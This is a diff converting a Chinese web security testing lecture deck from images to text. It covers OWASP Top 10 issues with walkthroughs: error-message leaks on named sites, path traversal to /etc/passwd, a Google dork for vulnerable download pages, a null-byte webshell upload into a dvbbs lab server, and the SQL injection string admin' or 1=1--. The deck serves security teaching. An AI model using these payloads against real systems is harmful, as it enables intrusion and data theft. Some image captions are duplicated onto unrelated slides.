@@ -47,18 +47,18 @@ locator_type: slide
 <!-- slide: 3 -->
 
 - Web来源于World Wide Web，Web系统是Internet的重要组成部分，形形色色的Web系统正在改变着我们的生活：
-![image](assets/software-testing-035/image-001.png)
-![image](assets/software-testing-035/image-002.png)
-![image](assets/software-testing-035/image-003.png)
+淘宝网（橙色标志）。
+当当网（dangdang.com）。
+ICBC 中国工商银行。
 - 网上购物
 - 网上汇款交费
 - 写博客
 - Web小游戏
-![image](assets/software-testing-035/image-004.jpg)
+一张巴拉克·奥巴马挥手的新闻照片，右下角有 XINHUANET 水印。
 - 竞选
 - 网上营业厅
 - Web丰富了我们的生活
-![image](assets/software-testing-035/image-005.jpg)
+EXPO 2010 SHANGHAI CHINA；中国电信 CHINA TELECOM；中国2010年上海世博会全球合作伙伴 / Global Partner of Expo 2010 Shanghai China；网上营业厅·广东 / Guangdong e-Customer Service Center。
 
 <!-- slide: 4 -->
 
@@ -70,47 +70,60 @@ locator_type: slide
 
 ## 安全系统防护体系
 
-![image](assets/software-testing-035/image-006.png)
+
 - 系统之间数据通信和会话访问不被非法侵犯。
-![image](assets/software-testing-035/image-007.png)
+
 - 网络平台、操作系统、基础通用应用平台(服务/数据库等)的安全。
-![image](assets/software-testing-035/image-008.png)
+
 - 基础设施的物理安全。
-![image](assets/software-testing-035/image-009.png)
+
 - 系统数据的机密性、完整性、访问控制和可恢复性。
-![image](assets/software-testing-035/image-010.png)
+
 - 业务运行逻辑安全/业务资源的访问控制；业务交往的不可抵赖性/业务实体的身份鉴别/业务数据的真实完整性
-![image](assets/software-testing-035/image-011.png)
+
 - 实体安全
-![image](assets/software-testing-035/image-012.png)
+
+
+## 安全系统防护体系
+|序号|安全要素|内容|
+|---:|---|---|
+|1|实体安全|基础设施的物理安全。|
+|2|平台安全|网络平台、操作系统、基础通用应用平台(服务/数据库等)的安全。|
+|3|数据安全|系统数据的机密性、完整性、访问控制和可恢复性。|
+|4|通信安全|系统之间数据通信和会话访问不被非法侵犯。|
+|5|应用安全|业务运行逻辑安全/业务资源的访问控制；业务交往的不可抵赖性/业务实体的身份鉴别/业务数据的真实完整性。|
+|6|运行安全|对系统安全性的动态维护和保障，控制由于时间推移和系统运行导致安全性的变化。|
+|7|管理安全|对相关人员、技术和操作进行管理，总揽以上各安全要素进行控制。|
+
+
 - 通信安全
-![image](assets/software-testing-035/image-013.png)
+
 - 应用安全
-![image](assets/software-testing-035/image-014.png)
+
 - 数据安全
-![image](assets/software-testing-035/image-015.png)
+
 - 1
-![image](assets/software-testing-035/image-016.png)
+
 - 平台安全
-![image](assets/software-testing-035/image-017.png)
+
 - 2
-![image](assets/software-testing-035/image-018.png)
+
 - 3
-![image](assets/software-testing-035/image-019.png)
+
 - 4
-![image](assets/software-testing-035/image-020.png)
+
 - 5
-![image](assets/software-testing-035/image-021.png)
+
 - 6
-![image](assets/software-testing-035/image-022.png)
+
 - 7
-![image](assets/software-testing-035/image-023.png)
+
 - 对系统安全性的动态维护和保障，控制由于时间推移和系统运行导致安全性的变化。
-![image](assets/software-testing-035/image-024.png)
+
 - 运行安全
-![image](assets/software-testing-035/image-025.png)
+
 - 对相关人员、技术和操作进行管理，总揽以上各安全要素进行控制。
-![image](assets/software-testing-035/image-026.png)
+
 - 管理安全
 
 <!-- slide: 6 -->
@@ -120,16 +133,26 @@ locator_type: slide
 - 数据层
 - 中间层
 - 客户端
-![image](assets/software-testing-035/image-027.png)
-![image](assets/software-testing-035/image-028.png)
+
+
+## Web 应用的架构
+客户端（台式计算机、移动设备、笔记本）分别与 Internet 双向通信；Internet ↔ 防火墙 ↔ 中间层（Web 服务器、应用服务器）↔ 数据层（数据库，示意两个数据库）。
+
+
+
 - Internet
-![image](assets/software-testing-035/image-029.png)
-![image](assets/software-testing-035/image-030.png)
-![image](assets/software-testing-035/image-031.png)
-![image](assets/software-testing-035/image-032.png)
-![image](assets/software-testing-035/image-033.png)
-![image](assets/software-testing-035/image-034.png)
-![image](assets/software-testing-035/image-035.png)
+
+
+
+
+
+
+## Web 应用的架构
+客户端（台式计算机、移动设备、笔记本）分别与 Internet 双向通信；Internet ↔ 防火墙 ↔ 中间层（Web 服务器、应用服务器）↔ 数据层（数据库，示意两个数据库）。
+
+
+
+
 - 防火墙
 - Web
 - 服务器
@@ -141,32 +164,43 @@ locator_type: slide
 
 ## 信息安全全景
 
-![image](assets/software-testing-035/image-036.png)
-![image](assets/software-testing-035/image-037.png)
-![image](assets/software-testing-035/image-038.png)
-![image](assets/software-testing-035/image-039.png)
-![image](assets/software-testing-035/image-040.png)
-![image](assets/software-testing-035/image-041.png)
-![image](assets/software-testing-035/image-042.png)
-![image](assets/software-testing-035/image-043.png)
-![image](assets/software-testing-035/image-044.png)
-![image](assets/software-testing-035/image-045.png)
-![image](assets/software-testing-035/image-046.png)
-![image](assets/software-testing-035/image-047.png)
-![image](assets/software-testing-035/image-048.png)
-![image](assets/software-testing-035/image-049.png)
-![image](assets/software-testing-035/image-050.png)
-![image](assets/software-testing-035/image-051.png)
-![image](assets/software-testing-035/image-052.png)
-![image](assets/software-testing-035/image-053.png)
-![image](assets/software-testing-035/image-054.png)
-![image](assets/software-testing-035/image-055.png)
+
+
+## 信息安全全景
+|区域|保护方式/示意|
+|---|---|
+|桌面|防病毒保护（台式机、移动设备、笔记本）|
+|传输|数据加密、SSL|
+|网络|防火墙、IDS/IPS|
+|Web应用|四个服务器图标，按上下两组相连，左侧支线联通上下组。|
+IDS（入侵诊断系统）；IPS（入侵防御系统）。
+
+
+防病毒保护
+信息安全全景从左到右依次为桌面、传输、网络、Web应用。桌面：防病毒保护，涵盖台式电脑、手持设备、笔记本。
+
+传输：数据加密、SSL。
+传输
+
+
+Web应用
+
+网络：防火墙、IDS/IPS。
+网络
+
+
+
+
+
+
+Web应用栏：4台服务器排列成2×2，两行分别以水平连线连接，左侧竖线连接两行；网络栏通过横向连线连接Web应用栏。
+Web应用栏：4台服务器排列成2×2，两行分别以水平连线连接，左侧竖线连接两行；网络栏通过横向连线连接Web应用栏。
 - Web
 - 服务器
 - 应用
 - 服务器
-![image](assets/software-testing-035/image-056.png)
-![image](assets/software-testing-035/image-057.png)
+Web应用栏：4台服务器排列成2×2，两行分别以水平连线连接，左侧竖线连接两行；网络栏通过横向连线连接Web应用栏。
+Web应用栏：4台服务器排列成2×2，两行分别以水平连线连接，左侧竖线连接两行；网络栏通过横向连线连接Web应用栏。
 - IDS(入侵诊断系统)
 - IPS(入侵防御系统)
 
@@ -192,7 +226,7 @@ locator_type: slide
 - 人力系统
 - 计费系统
 - 定制的应用程序
-![image](assets/software-testing-035/image-058.png)
+Web系统逐渐成为企业安全边界之一：原示意分网络层及应用层；网络层包括防火墙、加固OS、Web服务器、应用服务器，应用层为定制的应用程序，右侧为数据库、历史遗留系统、Web Services、文件目录、人力系统、计费系统。图示应用层攻击跨过网络层防护，表明仅使用防火墙、SSL、IDS等网络层措施无法阻止或检测应用层攻击。
 - 应用层攻击
 - 仅仅使用网络层的防护手段 (防火墙, SSL, IDS, 加固)
 - 无法阻止或检测到应用层攻击
@@ -204,7 +238,7 @@ locator_type: slide
 
 ## 而Web系统的安全性参差不齐……
 
-![image](assets/software-testing-035/image-059.png)
+
 - 复杂应用系统代码量大、开发人员多、难免出现疏忽；
 - 系统屡次升级、人员频繁变更，导致代码不一致；
 - 历史遗留系统、试运行系统等多个Web系统共同运行于同一台服务器上；
@@ -234,7 +268,7 @@ locator_type: slide
 
 ## 定制开发的Web应用 = 企业安全的阿基里斯之踵
 
-![image](assets/software-testing-035/image-060.jpg)
+
 - “目前，75% 的攻击发生在应用层”
 - Gartner, 2006
 - “2006年前9个月内新发现4,375 个漏洞. Web漏洞是其中最普遍的三类之一.”
@@ -243,7 +277,7 @@ locator_type: slide
   - Gartner, 09/2005
   - “到2009年, 80%的企业都将成为应用层攻击的受害者”.
   - Gartner, 2007
-![image](assets/software-testing-035/image-061.jpg)
+
 
 <!-- slide: 11 -->
 
@@ -253,9 +287,9 @@ locator_type: slide
 - 攻击方法
 - 攻击工具
 - 系统漏洞
-![image](assets/software-testing-035/image-062.png)
+Web系统逐渐成为企业安全边界之一：原示意分网络层及应用层；网络层包括防火墙、加固OS、Web服务器、应用服务器，应用层为定制的应用程序，右侧为数据库、历史遗留系统、Web Services、文件目录、人力系统、计费系统。图示应用层攻击跨过网络层防护，表明仅使用防火墙、SSL、IDS等网络层措施无法阻止或检测应用层攻击。
 - 防范措施
-![image](assets/software-testing-035/image-063.png)
+Web攻击场景：上部为黑客相关因素（攻击动机、攻击方法、攻击工具），下部Web服务器的攻击面为系统漏洞及防范措施；动机关联方法/工具，图中实线表示方法及工具与系统漏洞的关系，虚线表示与防范措施的关系。
 - 攻击面（attack surface）
 - Web服务器
 - 黑客
@@ -275,7 +309,7 @@ locator_type: slide
 - 网页挂木马，攻击访问网页的特定用户群；
 - 仿冒系统发布方，诱骗用户执行危险操作，例如用木马替换正常下载文件，要求用户汇款等；
 - ……
-![image](assets/software-testing-035/image-064.jpg)
+截图示例：Microsoft Internet Explorer窗口中中国移动网页（www.chinamobile.com）的黑底红字显示：“恳请移动的话费能便宜点不.......”以及“Hacked by 【935fa12ec828a3f3】”。该页面展示网页篡改的历史示例。
 - 常用的挂马exploit
 - MS07-017 MS Windows Animated Cursor (.ANI) Remote Exploit
 - MS07-019
@@ -333,12 +367,12 @@ locator_type: slide
   - HTTP协议完全可见（可以完全操作所有的攻击点）
   - 支持HTTPS (包括客户端证书)
   - 全程数据与状态记录，可随时回顾
-![image](assets/software-testing-035/image-065.png)
+
 - http://www.owasp.org
 - OWASP=Open Web Application Security Project，OWASP是最权威的Web应用安全开源合作组织，其网站上有大量的Web应用安全工具与资料。
 - Nokia是其成员之一
 - WebScarab是OWASP组织推出的开源工具，可应用于一切基于HTTP协议系统的调试与攻击；
-![image](assets/software-testing-035/image-066.jpg)
+
 
 <!-- slide: 15 -->
 
@@ -382,13 +416,32 @@ locator_type: slide
 
 ## 安全防护策略
 
-![image](assets/software-testing-035/image-067.png)
+
+
+| 安全防护策略 | 说明 |
+|---|---|
+| 安全日志 | 记录非法用户的登录名、操作时间、IP地址及内容等。 |
+| 入侵检测 | 从系统内部和各种网络资源中主动采集信息，从中分析可能的网络入侵或攻击。 |
+| 隔离防护 | 将系统中的安全部分与非安全部分进行隔离的措施，主要是防火墙和协议隔离。 |
+| 漏洞扫描 | 对软件系统及网络系统进行与安全相关的检测，找出安全隐患和可被黑客利用的漏洞。 |
+| 病毒防治 | 采用集中式管理，分布式杀毒等防毒技术。 |
+
+
 
 <!-- slide: 18 -->
 
 ## 安全性测试的方法
 
-![image](assets/software-testing-035/image-068.png)
+
+
+| 方法 | 说明 |
+|---|---|
+| 功能测试 | 对涉及到安全的软件功能：用户管理、权限管理、加密系统、认证系统等进行测试。采用黑盒测试方法。 |
+| 漏洞扫描 | 使用特定的漏洞扫描软件完成。漏洞扫描软件分为主机漏洞扫描（Host Scanner）和网络漏洞扫描（Network Scanner）。 |
+| 安全日志测试 | 测试日志的完整性、正确性。 |
+| 模拟攻击试验 | 冒充、重演、消息篡改、服务拒绝、内部攻击、外部攻击、陷阱门、木马等。 |
+
+
 
 <!-- slide: 19 -->
 
@@ -431,19 +484,19 @@ locator_type: slide
 
 ## OWASP TOP 10，您打算从哪里开始？
 
-![image](assets/software-testing-035/image-069.png)
-![image](assets/software-testing-035/image-070.png)
-![image](assets/software-testing-035/image-071.png)
-![image](assets/software-testing-035/image-072.png)
-![image](assets/software-testing-035/image-073.png)
-![image](assets/software-testing-035/image-074.png)
-![image](assets/software-testing-035/image-075.png)
-![image](assets/software-testing-035/image-076.png)
-![image](assets/software-testing-035/image-077.png)
-![image](assets/software-testing-035/image-078.png)
-![image](assets/software-testing-035/image-079.png)
-![image](assets/software-testing-035/image-080.png)
-![image](assets/software-testing-035/image-081.png)
+
+住宅安全类比总览：一幢带阁楼、二楼阳台的独立住宅，左侧相连车库，有车库门、蓝色侧门；正面棕色入户门及卷帘窗；右侧通向露台的玻璃门和侧墙窗、地下室小窗及灰色侧门；庭院有围栏、车、自行车、梯子、池塘与狗窝。
+蓝衣人物蹲在蓝色侧门前，检查门锁。
+蓝衣人物跪在车库门前，检查门底。
+蓝衣人物蹲在棕色入户门旁，检查门锁。
+蓝衣人物站在卷帘窗前，透过窗帘观察。
+蓝衣人物将梯子置于卷帘窗附近，表示住宅高处也可能存在入口。
+蓝衣人物跌倒在露台栏杆旁，面对玻璃门。
+蓝衣人物站在梯子上，面对侧墙窗。
+蓝衣人物在地下室小格窗旁检查窗户。
+蓝衣人物蹲在灰色侧门前，自行车停在旁边。
+蓝衣人物蹲在房屋外墙的设备旁，身边有工具箱。
+蓝衣人物站在二楼阳台，检查窗户。
 - 2
 - 3
 - 4
@@ -519,7 +572,21 @@ locator_type: slide
 |---|---|---|
 
 - 防范措施：图片认证码，双因素认证
-![image](assets/software-testing-035/image-082.jpg)
+
+
+手机配置网页示例：
+- 手机型号：Nokia 6300
+- 归属地：China
+- 网络：China Mobile
+- WAP服务供应商：WAP over GPRS
+- MMS服务供应商：MMS over GPRS
+- 接入点：Internet over GPRS
+- 安全措施：（为了帮助防止自动使用）请输入图像内显示的字符。（附扭曲字符图形验证码示例）
+- 手机号码：+8613912345678
+- 请用“国际”格式输入电话号码。1. 输入中国的国家代码：+86。2. 去掉开头的零。例如：中国的移动电话号码是：013801234567，就应输入：+8613801234567。
+- 按钮：上一步、定制设置数据。
+
+
 
 <!-- slide: 28 -->
 
@@ -538,7 +605,19 @@ locator_type: slide
 ## 2007 OWASP 第6名：Case 1
 
 - 泄露服务器Tomcat版本
-![image](assets/software-testing-035/image-083.jpg)
+
+
+浏览器地址（域名遮挡）：http://[遮挡]/upfiles/cfotrend.jpg
+
+HTTP Status 404 - /upfiles/cfotrend.jpg
+
+- type Status report
+- message /upfiles/cfotrend.jpg
+- description The requested resource (/upfiles/cfotrend.jpg) is not available.
+
+Apache Tomcat/5.0.30
+
+
 
 <!-- slide: 30 -->
 
@@ -546,28 +625,60 @@ locator_type: slide
 
 - 泄露数据库查询语句；
 - 泄露数据库为Oracle；
-![image](assets/software-testing-035/image-084.jpg)
+
+
+地址：`http://[域名遮挡]/download_show.jsp?softwareId=1291'`。网页显示异常，右侧文本截断：
+```text
+java.sql.SQLException: ORA-01756: quoted string not properly terminated SQL:select
+softwareid,sortid,softname,softlanguage,softsize,decode(nvl(softver,''),'','最新',so…
+softver,softputdate,softupdate,runset,factoryname,softdescr,downhit,articleid,softid,
+softwareid=1291'
+```
+
+
 
 <!-- slide: 31 -->
 
 ## 2007 OWASP 第6名： Case 3
 
 - 泄露数据库为Microsoft SQL Server
-![image](assets/software-testing-035/image-085.jpg)
+
+
+Internet Explorer 页面（地址域名遮挡）：`/mainframe.asp?pageid=72'`。
+```text
+Microsoft OLE DB Provider for SQL Server 错误 '80040e14'
+第 1 行: ''' 附近有语法错误。
+/mainframe.asp, 行86
+```
+ETS TOEIC（托业考试）网页导航： 首页、考生报名专区、下载中心、服务模式、授权报名咨询站。
+
+
 
 <!-- slide: 32 -->
 
 ## 2007 OWASP 第6名： Case 4
 
 - 泄露数据库为MySQL
-![image](assets/software-testing-035/image-086.jpg)
+
+
+Internet Explorer 中 Bose 网站截图（地址和站名部分涂黑）。地址末段：`php?tid=3'`。会员登录、购物车、快速搜索；中文 / English。导航：首页、Bose 产品、Bose 科技、Bose 专卖店、服务中心、关于 Bose、最新动态、Bose Club。
+错误信息：You have an error in your SQL syntax; check the manual that corresponds to your MySQL server version for the right syntax to use near '3''' at line 1
+
+
 
 <!-- slide: 33 -->
 
 ## 2007 OWASP 第6名： Case 5
 
 - 泄露服务器目录
-![image](assets/software-testing-035/image-087.jpg)
+
+
+SARDS 2 网页（Internet Explorer）：`http://www.indologie.uni-halle.de/Sards2/index.php?page=`。导航 Home、About us、Add、Sponsor、Contact；Menu、Search。
+```text
+Fatal error: main() [function.require]: Failed opening required '' (include_path='.:') in /www/data/indologie/Sards2/index.php on line 124
+```
+
+
 
 <!-- slide: 34 -->
 
@@ -609,7 +720,7 @@ locator_type: slide
 
 - 目标：获取服务器的etc/passwd文件
 - 方法：Web服务器一般缺省不允许攻击者访问Web根目录以外的内容。但是对Web应用却不做限制，因此……
-![image](assets/software-testing-035/image-088.png)
+Web系统逐渐成为企业安全边界之一：原示意分网络层及应用层；网络层包括防火墙、加固OS、Web服务器、应用服务器，应用层为定制的应用程序，右侧为数据库、历史遗留系统、Web Services、文件目录、人力系统、计费系统。图示应用层攻击跨过网络层防护，表明仅使用防火墙、SSL、IDS等网络层措施无法阻止或检测应用层攻击。
 - 操作系统
 - Web应用
 - Web服务器
@@ -625,7 +736,13 @@ locator_type: slide
 ## 对象直接引用
 
 - Step 1.右键点击中间的图片，查看其链接属性：
-![image](assets/software-testing-035/image-089.jpg)
+
+
+phpTrafficA: statistics for www.thaidir.org。浏览器地址：`http://traffic-analysis.elynex.com/index.php?mode=stats&sid=831836&lang=en`。
+左栏：Main（Summary、New trends、Daily、Weekly、Monthly）；Who（Operating system、Browser、Country）；Pages（Individual page statistics）；Latest visitors（Details、Path）；Navigation（Path analysis、Entry/exit pages）。
+页面图表 Daily visits，横轴 06/07、07/07、08/07、09/07；左轴 Page views（0—500，每100刻度），右轴 Unique visitors（0—60，每10刻度），红色柱为 Page views，蓝色折线为 Unique visitors。红柱大部分低于100，单次峰值约430；蓝线波动约10—40，8月附近最高约48。此图为网页图像属性检查示例，访问量本身不是教学题目数据。
+
+
 
 <!-- slide: 38 -->
 
@@ -633,21 +750,57 @@ locator_type: slide
 
 - Step 2.
 - 是否观察到其中file是作为plotStat.php的一个参数传入，那么我们用file指向其他敏感文件试试看：
-![image](assets/software-testing-035/image-090.jpg)
+
+
+Properties → General：
+- 文件名：plotStat.php?file=tmp.1190116885.txt.php
+- Protocol: HyperText Transfer Protocol
+- Type: HTML Document
+- Address (URL): http://traffic-analysis.elynex.com/plotStat.php?file=tmp.1190116885.txt.php
+- Size: 4428 bytes
+- Dimensions: 600 × 250 pixels
+- Created: 2007-9-18
+- Modified: 2007-9-18
+- OK、Cancel、Apply（禁用）
+
+
 
 <!-- slide: 39 -->
 
 ## 对象直接引用
 
 - Step 3. 构造参数/../../../../../../../../../etc/passwd拿到etc/passwd!
-![image](assets/software-testing-035/image-091.jpg)
+
+
+Internet Explorer 示例：地址栏呈现 plotStat.php 的 file 参数中重复上级目录片段，末尾为 /etc/passwd；浏览器显示 Unix 账户记录。原截图右侧和底部被裁切，以下为清晰可辨的文本及片段：
+```text
+root:x:0:0:root:/root:/bin/bash bin:x:1:1:bin:/bin:/sbin/nologin daemon:x…
+adm:x:3:4:adm:/var/adm:/sbin/nologin lp:x:4:7:lp:/var/spool/lpd:/sbin/no…
+shutdown:x:6:0:shutdown:/sbin:/sbin/shutdown halt:x:7:0:halt:/sbin:/sbin/…
+mail:x:8:12:mail:/var/spool/mail:/sbin/nologin news:x:9:13:news:/var/spo…
+uucp:x:10:14:uucp:/var/spool/uucp:/sbin/nologin operator:x:11:0:operator:…
+games:x:12:100:games:/usr/games:/sbin/nologin gopher:x:13:30:gopher:/var/…
+User:/var/ftp:/sbin/nologin nobody:x:99:99:Nobody:/:/sbin/nologin vcsa:x:…
+owner:/dev:/sbin/nologin mailnull:x:47:47::/var/spool/mqueue:/dev/null rp…
+ntp:x:38:38::/etc/ntp:/sbin/nologin rpc:x:32:32:Portmapper RPC user:/:/sb…
+```
+
+
 
 <!-- slide: 40 -->
 
 ## 对象直接引用
 
 - Step 4. 推广开去：攻击，Google搜索 inurl:"download.jsp?file="：
-![image](assets/software-testing-035/image-092.jpg)
+
+
+Google 搜索历史截图：查询词 `inurl:"download.jsp?file="`；网页、图片、资讯、地图、论坛、更多；Google 搜索、高级搜索、使用偏好；所有网页、中文网页、简体中文网页。约有711项符合查询结果。
+首条：[PDF] Annual Report 2006
+文件格式：PDF/Adobe Acrobat - HTML 版。
+Lufthansa Cargo AG. 2006, in thousands of euros. 2005, in thousands of euros. Economic Indicators (IFRS). Sales revenues. 2844928. 2752450. Pre-tax profit. 120660. 117058. Operating profit. 81525. 108176. Staff costs ...
+结果地址显示 Lufthansa Cargo 网站的 Jahresbericht_2006_e.pdf。
+
+
 
 <!-- slide: 41 -->
 
@@ -673,7 +826,22 @@ locator_type: slide
 ## 真实的故事
 
 - Google-Docs用户可以偷窃所有其他用户的文档！
-![image](assets/software-testing-035/image-093.jpg)
+
+
+Google Docs 分享界面：Preview、Print、Email、Share（选中）、Publish。
+This document is currently shared.
+- Email everyone
+- Create event with everyone
+- Preview document as a viewer
+- View RSS feed of document changes
+Collaborators (2) - remove all
+Collaborators may edit the document.
+- Me - owner
+- 另一协作者名称不清晰
+- Email collaborators（红框标出）
+- Create event with collaborators
+
+
 - 在google-docs上有个链接可以将您的文档发送给合作者。
 - GET /Dialogs/EmailDocument?DocID=<ANY DOC ID HERE> HTTP/1.1
 - 然而，google却没有检查参数中的DOCID是否属于您。所以，您可以猜测他人文档的ID并利用这个链接让google把文档邮给您。
@@ -756,15 +924,40 @@ locator_type: slide
 ## 恶意代码执行：Case dvbbs
 
 - Step 1.注册一个普通用户，并修改基本资料，其中提供了头像上传界面。
-![image](assets/software-testing-035/image-094.jpg)
+
+
+动网先锋论坛--修改基本资料（Microsoft Internet Explorer），地址 http://192.168.230.2/dvbbs/mymodify.asp。导航：控制面板首页、基本资料修改、用户密码修改、联系资料修改、用户…（截断）。
+基本设置选项：
+- 性别：请选择您的性别；酷哥（选中）、靓妹。
+- 生日：如不想填写，请全部留空；年、月、日下拉框。
+- 头像：您可以选择一个个性图片，当你发表时将显示在您的名字下方。如果你填写了下面的自定义头像部分，那么你的头像以自定义的为准。否则，请你留空自定义头像的所有栏目！
+- 关于自定义头像：你也可以在这里给出你自定义头像的 URL 地址，头像的高度和宽度(像素)。如果不想要自定义头像，请将相应栏目全部留空！
+- 论坛头像选择：image27.gif；[头像预览]。Browse...、上传。
+- 自定义头像地址：userface/image27.gif；宽度 32（0—120的整数）；高度 32（0—120的整数）。
+
+
 
 <!-- slide: 49 -->
 
 ## 恶意代码执行：Case dvbbs
 
 - Step 2. 为了更仔细了解这个页面，使用IE的查看源码功能，发现文件上传是一个Iframe.
-![image](assets/software-testing-035/image-095.jpg)
-![image](assets/software-testing-035/image-096.jpg)
+
+
+```html
+</tr>
+<tr>
+  <td width="*" class=tablebody1>
+<iframe name="ad" frameborder=0 width=250 height=26 scrolling=no src=reg_upload.asp></iframe>
+<br>自定义头像地址: <input type="TEXT" name="myface" size=30 maxlength=100 value=userface/image27
+<br>宽&nbsp;&nbsp;&nbsp;&nbsp;度: <input type="TEXT" name="width" size=3 maxlength=3 value=32>0-
+<br>高&nbsp;&nbsp;&nbsp;&nbsp;度: <input type="TEXT" name="height" size=3 maxlength=3 value=32>0-
+<br>
+```
+（末端文字被截图裁切，仅转录可见部分。）
+
+
+Microsoft Internet Explorer 页面：`http://192.168.230.2/dvbbs/reg_upload.asp`；菜单 File、Edit、View、Favorites、Tools、Help；Back、Search、Favorites；Address；文件输入框、Browse...、上传。
 - Step 3. 直接在IE中访问这个iframe页面，出现了一个简洁的上传接口.
 
 <!-- slide: 50 -->
@@ -772,10 +965,34 @@ locator_type: slide
 ## 恶意代码执行：Case dvbbs
 
 - Step 4. 再仔细查看这个页面的源代码，发现filepath字段.可惜是隐藏的，注意编码方式：multipart/form-data。
-![image](assets/software-testing-035/image-097.jpg)
+
+
+```html
+99   <td class=tablebody1>
+100 <form name="form" method="post" action="upfile.asp" enctype="multipart/form-data" >
+101 <input type="hidden" name="filepath" value="uploadFace">
+102 <input type="hidden" name="act" value="upload">
+103 <input type="file" name="file1">
+104 <input type="hidden" name="fname">
+105 <input type="submit" name="Submit" value="上传" onclick="fname.value=file1.value,parent.document.forms[0].Subm
+106 parent.document.forms[0].Submit2.disabled=true;">
+107 </form>
+```
+截图右侧105行截断。
+
+
 - Step 5. 打开WebScarab，设置IE代理为本地8008端口，并使用WebScarab的揭示隐藏字段的功能：
-![image](assets/software-testing-035/image-098.jpg)
-![image](assets/software-testing-035/image-099.jpg)
+WebScarab → Proxy → Miscellaneous。可见主标签：Summary、Messages、Proxy、Manual Request、WebServices；子标签 Listeners、Manual Edit、Bean Shell、Miscellaneous。选项：Reveal hidden fields in HTML pages: ☑（红圈）；Prevent browser from caching content: ☐；Inject known cookies into requests: ☐；Get cookies from responses: ☑。
+
+
+旧版 Internet Explorer，Address: `http://192.168.230.2/dvbbs/reg_upload.asp`。
+- [hidden field name = 'filepath']: uploadFace
+- [hidden field name = 'act']: upload
+- 文件输入框，Browse...
+- [hidden field name = 'fname']: 空
+- 上传
+
+
 - 揭示隐藏字段
 
 <!-- slide: 51 -->
@@ -784,14 +1001,28 @@ locator_type: slide
 
 - Step 6. 我们在filepath后面追加上\web.asp@
 - 然后把我们要上传的恶意asp文件（一个asp编写的远程控制页面，也即通常说的WebShell）改名为web.jpg，上传；
-![image](assets/software-testing-035/image-100.jpg)
+
+
+Internet Explorer，Address: `http://192.168.230.2/dvbbs/reg_upload.asp`。
+- [hidden field name = 'filepath']: `uploadFace\web.asp@`（可见首字母边缘裁切）
+- [hidden field name = 'act']: upload
+- 文件输入框可见部分 `Hack\upload\web.jpg`，Browse...
+- [hidden field name = 'fname']: 空
+- 上传
+
+
 
 <!-- slide: 52 -->
 
 ## 恶意代码执行：Case dvbbs
 
 - Step 7.注意打开webscarab的拦截功能
-![image](assets/software-testing-035/image-101.jpg)
+
+
+WebScarab → Proxy → Manual Edit. 菜单 File、View、Tools、Help；主标签 Summary、Messages、Proxy、Manual Request、WebServices、Spider、Extensions；子标签 Listeners、Manual Edit、Bean Shell、Miscellaneous。
+Intercept requests: ☑（红圈）；Case Sensitive Regular Expressions?: ☐；Methods: GET、POST（红框）、HEAD、PUT、DELETE、TRACE、PROPFIND、OPTIONS；Include Paths matching: `.*`；Exclude paths matching: 图中列出 gif、jpg、png、css、js、ico、swf、axd 的正则匹配；Intercept responses: ☐。
+
+
 
 <!-- slide: 53 -->
 
@@ -803,7 +1034,13 @@ locator_type: slide
 - Filename = formPath&时间&.&jpg
 - 因此web.jpg文件上传后，服务器保存为
 - Filename=uploadFace\web.asp
-![image](assets/software-testing-035/image-102.jpg)
+
+
+WebScarab 请求窗口 Parsed / Raw；Method: POST；URL: `http://192.168.230.2:80/dvbbs/upfile.asp`。
+Headers: Accept: image/gif, image/x-xbitmap, image/jpeg, image/pjpeg, application/x-shockwave...；Referer: `http://192.168.230.2/dvbbs/reg_upload.asp`；Accept-Language: zh-cn；Content-Type: multipart/form-data; boundary（边界值末尾7d734b51900fe）；Accept-Encoding: gzip, deflate；User-Agent: Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1; .NET CLR 1.1.4322)；Host: 192.168.230.2；Content-Length: 23908；Proxy-Connection: Keep-Alive；Pragma: no-cache；Cookie: aspsky（含userhidden、password、userid、userclass等字段，凭证值不复制）。
+MultiPart / Hex 面板，列 Position、0–F、String；可见 `Content-Disposition: form-data; name="filepath"` 及 `uploadFace\web.asp@`。红框指向偏移00000070行的 `40` 字节，原图红字标注“替换为00”。
+
+
 
 > 备注：http://www.yunsec.net/a/security/web/jbst/2012/0212/10080.html
 
@@ -812,7 +1049,7 @@ locator_type: slide
 ## 恶意代码执行：Case dvbbs
 
 - Step 8.访问web.asp，显示出我们的webshell，登录密码是12345；
-![image](assets/software-testing-035/image-103.jpg)
+十七内测版 - Microsoft Internet Explorer。Address: `http://192.168.230.2/dvbbs/uploadFace/web.asp`。页面：请您输入密码：［空输入框］ 登陆。
 - 这种攻击又成为“空字节注入”，通常适用于multipart/form-data方式提交的HTTP请求，且一般文件上传都使用此类请求。
 - 空字节可以被插入到文件名，这样文件名可以被添加任意扩展名，而写入文件的时候，空字节以后的部分都会被忽略掉。
 - 。
@@ -854,7 +1091,7 @@ locator_type: slide
 
 - 目标：借Web应用的”刀“来攻击服务器数据库或操作系统
 - 方法：检查Web应用调用数据库服务器或操作系统功能所有调用点，检查是否能构造恶意输入，进而影响调用命令。下面重点讲解SQL Injection。
-![image](assets/software-testing-035/image-104.png)
+Web系统逐渐成为企业安全边界之一：原示意分网络层及应用层；网络层包括防火墙、加固OS、Web服务器、应用服务器，应用层为定制的应用程序，右侧为数据库、历史遗留系统、Web Services、文件目录、人力系统、计费系统。图示应用层攻击跨过网络层防护，表明仅使用防火墙、SSL、IDS等网络层措施无法阻止或检测应用层攻击。
 - 操作系统
 - Web应用
 - 数据库服务器
@@ -873,7 +1110,15 @@ locator_type: slide
 
 - /login.asp
 - 管理员
-![image](assets/software-testing-035/image-105.jpg)
+
+
+管理员登录
+- 用户名称：admin
+- 用户密码：●●●●●●●●
+- 验证码：2001；请在左边输入 2001
+- 确认、清除
+
+
 - 管理员
 - 程序员考虑的场景:
 - Username: admin
@@ -893,7 +1138,15 @@ locator_type: slide
 - SELECT COUNT(*)
 - FROM Users
 - WHERE username='admin' OR 1=1 -- 'and password='1'
-![image](assets/software-testing-035/image-106.jpg)
+
+
+管理员登录
+- 用户名称：`admin' or 1=1--`
+- 用户密码：●
+- 验证码：6796；请在左边输入 6796
+- 确认、清除
+
+
 - /login.asp
 - 攻击者
 - 登录成功！
@@ -954,7 +1207,12 @@ http://www.w3school.com.cn/sql/sql_union.asp
 
 ## 打开论坛，不用登录，直接查看用户属性
 
-![image](assets/software-testing-035/image-107.jpg)
+
+
+Siemens Training Forum SQL版 V2001 - Microsoft Internet Explorer；SIEMENS；Address: `http://192.168.230.2/bbs/pop_profile.asp?mode=display&id=1`。
